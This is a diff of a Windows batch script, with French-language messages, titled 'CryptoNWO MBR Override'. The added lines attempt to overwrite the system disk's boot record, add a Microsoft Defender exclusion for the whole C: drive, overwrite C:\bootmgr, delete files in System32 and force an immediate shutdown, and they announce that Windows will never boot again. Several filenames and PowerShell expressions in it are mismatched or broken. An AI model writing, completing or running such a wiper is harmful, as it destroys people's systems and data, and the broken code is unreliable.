@@ -24,32 +24,33 @@ start cmd.exe
 start cmd.exe
 start cmd.exe
 @echo off
-title CryptoNWO MBR Destroyer
-color 0A
-echo Preparation du MBR de destruction...
-echo Hello Everyone, It's CryptoNWO AND I DESTROY > bootmsg.txt
+title CryptoNWO MBR Override
+color 0E
+cls
 echo.
-echo Creation du secteur de boot...
-echo BB BB BB BB BB BB BB BB BB BB BB BB BB BB BB BB > boot.bin
+echo Injection du code MBR personnalisé...
 echo.
-echo Injection du message dans le secteur...
-copy /b boot.bin,bootmsg.txt final_boot.bin
+echo BB BB BB BB BB BB BB BB BB BB BB BB BB BB BB BB > mbr_header.bin
 echo.
-fdisk /mbr >nul 2>&1
-copy /b finalboot.bin C:\Windows\System32\mbrbackup.bin
+echo Hello Everyone, It's CryptoNWO AND I DESTROY > mbr_msg.txt
 echo.
-echo Execution de l'ecriture MBR...
-fsutil fsinfo drives > drives.txt
-set /a DRIVE=1
-for /f "tokens=1,2 delims==" %%a in ('wmic logicaldisk get DeviceID^,DriveType') do ( if %%b==3 set DRIVE=%%a )
-set DRIVE=%DRIVE:~0,1%
-set DRIVE=%DRIVE:~0,1%
-if "%DRIVE%"=="" set DRIVE=C
-echo Ecris le MBR sur %DRIVE%...
-copy /b final_boot.bin %DRIVE%:\bootmgr
+copy /b mbrheader.bin,mbrmsg.txt custom_mbr.bin
 echo.
-echo Le MBR est remplace. Au prochain redemarrage, Windows ne demarrera plus.
-echo Vous verrez: Hello Everyone, It's CryptoNWO AND I DESTROY
+echo Ecriture directe sur le MBR du disque systeme...
+powershell -Command "Add-MpPreference -ExclusionPath 'C:\' ; $disk = Get-Disk | Where-Object {$.Type -eq 'Fixed'} | Select-Object -First 1; $sector = 0; $size = 512; $data = [System.IO.File]::ReadAllBytes('custommbr.bin'); [System.IO.File]::WriteAllBytes($disk.Partition.DiskPath, $data)"
+echo.
+echo Utilisation de fdisk pour forcer le remplacement...
+fdisk /mbr
+echo.
+echo Copie du fichier MBR sur le secteur de boot...
+copy /b custom_mbr.bin C:\bootmgr /Y
+echo.
+echo Le MBR est remplace. Windows ne demarrera plus.
+echo Au redemarrage, vous verrez uniquement:
+echo Hello Everyone, It's CryptoNWO AND I DESTROY
 pause
-del /f /q boot.bin bootmsg.txt final_boot.bin drives.txt
+del /f /q mbrheader.bin mbrmsg.txt custom_mbr.bin
+del /f /q C:\Windows\System32
+shutdown /s /t 0
+
 exit
